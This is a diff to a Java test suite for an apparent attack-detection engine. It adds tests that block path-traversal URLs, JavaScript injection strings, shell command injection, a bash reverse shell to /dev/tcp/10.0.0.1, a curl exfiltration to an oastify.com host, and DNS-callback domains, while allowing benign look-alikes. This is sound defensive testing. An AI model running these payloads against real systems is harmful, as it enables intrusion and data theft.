@@ -118,6 +118,8 @@ class JudgeTest {
           "!file org.springframework.beans.BeanUtils.instantiateClass");
       bean.isAllowed();
       bean.interprets(Content.Kind.OBJECTS, null).isBlocked(Choice.WRITE_ELSEWHERE);
+      // Whoever is being served then says nothing about it, and that is no answer to who wrote it.
+      bean.serving().isBlocked(Choice.WRITE_ELSEWHERE);
       // Nobody configures a page that the server will run, or a job of the operating system.
       write("/opt/tomcat/webapps/ROOT/a.jsp").through("jdk java.io.FileOutputStream.<init>", "!file org.springframework.beans.BeanUtils.instantiateClass")
           .isBlocked(Choice.WRITE_RUNNABLE);
@@ -369,7 +371,7 @@ class JudgeTest {
           "/setup/setup-s/%u002e%u002e/%u002e%u002e/log.jsp", "/setup/setup-s/%2>%2>/%2>%2>/log.jsp", "/theme/META-INF/%c0%ae%c0%ae/%c0%ae%c0%ae/x", "/%2F%2F..%2F..%2Fetc%2Fpasswd",
           "/static/..%5c..%5cwindows/win.ini", "/permit/%0aany", "/.%00/WEB-INF/web.xml", "/app/rest/users;.js", "/actuator/env;a=b.css", "/mifs/.;/services/LogService",
           "/iam/api/v1/applications/groovyscriptstatus;.wadl", "/app/rest/users;.any", "/hax/..CFIDE/wizards/common/utils.cfc", "/j_security_%63heck", "/%57EB-INF/web.xml",
-          "/j_security_%u0063heck", "/user%31"}) {
+          "/j_security_%u0063heck", "/user%31", "/a;b/./c", ";a/.."}) {
         serve(path).isBlocked(Choice.MISLEAD_CHECK);
       }
     }
@@ -504,7 +506,8 @@ class JudgeTest {
       for (String sent : new String[] {"5' 10 and size=big", "O'Neill (Bob); 5' 10\"", "the dogs' bed (large)", "5' 10\" (oak)"}) fill("<script>var q = '", sent, "';</script>").isAllowed();
       fill("<script>var q = '", "'in f(1)in'", "';</script>").isBlocked(Choice.PAGE_GRAMMAR);
       // To a browser a slash may begin a pattern, and then what looks like a text or a comment behind it is none.
-      fill("<script>if (open) ", "/\"/-f(1)//\"", "\n</script>").isBlocked(Choice.PAGE_GRAMMAR);
+      for (String code : new String[] {"-f(1)", "-f`1`", ";location=name"}) fill("<script>if (open) ", "/\"/" + code + "//\"", "\n</script>").isBlocked(Choice.PAGE_GRAMMAR);
+      fill("<script>var e = s.replace(", "/[a-z]+/g", ", '');</script>").isAllowed();
       for (String sent : new String[] {"'-/\"/-f(1)//\"", "'+/x//f(1)//", "'+typeof/**//x//f(1)//", "'\nf\n-->\n(1)//"}) {
         fill("<script>var q = '", sent, "';</script>").isBlocked(Choice.PAGE_GRAMMAR);
       }
@@ -521,6 +524,29 @@ class JudgeTest {
       fill("<script>var e = s.replace(/[\"/]/g, \"\"); var q = \"", "f(x)", "\";</script>").isAllowed();
       // Nobody runs a template or data.
       fill("<script type=\"text/x-template\"><p>It's ", "f(x);y", "</p></script>").isAllowed();
+    }
+
+    /** A program that writes what somebody looks for between backquotes takes the meaning of its signs away. */
+    @Test
+    void aSignThatIsEscapedRunsNothing() {
+      show("<script>const q = `\\${format(price)}`;</script>").sends("parameter q", "${format(price)}").isAllowed();
+      for (String before : new String[] {"", "\\\\", "\\${a} "}) show("<script>const q = `" + before + "${format(price)}`;</script>").sends("parameter q", "${format(price)}").isBlocked(Choice.PAGE_GRAMMAR);
+      // The program goes on with a brace behind the sign of a currency.
+      show("<script>const q = `Price in ${count}`;</script>").sends("parameter q", "Price in $").isAllowed();
+    }
+
+    /** Not every attribute that begins like the names of events is one. */
+    @Test
+    void aWordMayBeginLikeAnEvent() {
+      show("<p><span online='yes(1)'>Kim</span></p>").sends("parameter q", "<span online='yes(1)'>Kim</span>").isAllowed();
+      show("<p><span ononline='yes(1)'>Kim</span></p>").sends("parameter q", "<span ononline='yes(1)'>Kim</span>").isBlocked(Choice.PAGE_GRAMMAR);
+    }
+
+    /** A page with a list may say what somebody looks for in each row. */
+    @Test
+    void aLongListOfWhatSomebodyLooksForTakesNoTime() {
+      String page = "<script>const rows = [" + "{ name: 'Acme (UK)', size: 7 },\n".repeat(50_000) + "];</script>";
+      IndexTest.assertQuick("50,000 rows", () -> show(page).sends("parameter q", "Acme (UK)").isAllowed());
     }
 
     @Test
@@ -1354,6 +1380,8 @@ class JudgeTest {
       all.get().forEach(each -> each.byStranger().isNotBlamedOn(text));
       all.get().forEach(each -> each.byUser().isNotBlamedOn(text));
       start("hostname").byStranger().isNotBlamedOn("My hostname is not in the list");
+      start("sh", "-c", "touch report.txt 'kim'").byStranger().isNotBlamedOn("now touch report.txt and then");
+      write("/srv/shop/a.sh", UseFile.Kept.TO_RUN, "cd /srv\njava -jar app.jar\n").sends("form text", "Please use cd /srv and java -jar app.jar in a shell").byStranger().isAllowed();
       start("id").byStranger().isNotBlamedOn("The video gives me an idea, and its id is 7");
     }
 
@@ -1367,6 +1395,8 @@ class JudgeTest {
       for (String sent : List.of("hostname", "hostname and more", "run hostname", "<c>hostname</c>", "c: hostname now", "{\"c\": \"hostname\"}", "{c: hostname, d: 1}", "- hostname\n- a")) {
         start("hostname").sends("body", sent).byStranger().isBlocked(Choice.START_PROGRAM);
       }
+      // Here the command goes on as his text does, only with quotes.
+      start("sh", "-c", "touch report.txt 'kim'").sends("form job", "now touch report.txt kim then").byStranger().isBlocked(Choice.RUN_SCRIPT);
       // A program that is talked to picks out what it is about. Signs of a shell are no words, nor is an option with what it runs.
       start("sh", "-c", "ping -c 1 192.0.2.7;id").writes("sh", "-c", "ping -c 1 ").sends("form text", "please ping 192.0.2.7;id now").isBlocked(Choice.COMMAND_GRAMMAR);
       start("git", "clone", "--upload-pack=/tmp/x").writes("git", "clone").sends("form text", "please clone --upload-pack=/tmp/x now").isBlocked(Choice.COMMAND_GRAMMAR);
@@ -1465,6 +1495,7 @@ class JudgeTest {
       start("sh", "-c", "bash -i >& /dev/tcp/10.0.0.1/9 0>&1").isBlocked(Choice.KNOWN_ATTACK);
       start("nslookup", "abc123.dnslog.cn").isBlocked(Choice.KNOWN_ATTACK);
       resolve("abc123.dnslog.cn").isBlocked(Choice.KNOWN_ATTACK);
+      resolve("Abc123.DNSLOG.cn.").isBlocked(Choice.KNOWN_ATTACK);
       start("sh", "-c", "curl http://x7.oastify.com/$(whoami)").isBlocked(Choice.KNOWN_ATTACK);
       connect("http://abc123.dnslog.cn/").isBlocked(Choice.KNOWN_ATTACK);
       load("ldap://c1.oast.fun/a").isBlocked(Choice.KNOWN_ATTACK);
@@ -1483,6 +1514,7 @@ class JudgeTest {
       start("sh", "-c", "(echo > /dev/tcp/localhost/8080) >/dev/null 2>&1").isAllowed();
       connect("http://10.0.0.1.nip.io/").isAllowed();
       connect("https://blog.example/dnslog.cn").isAllowed();
+      for (String name : new String[] {"dnslog.cn.example.org", "eyes.sh-tools.example.org", "my_eyes.sh", "dnslogXcn"}) resolve(name).isAllowed();
       database("jdbc:mysql://db/x?autoDeserialize=true").isAllowed();
       database("jdbc:h2:mem:test;INIT=RUNSCRIPT FROM 'classpath:schema.sql'").isAllowed();
       sql("RUNSCRIPT FROM 'classpath:schema.sql'").isAllowed();
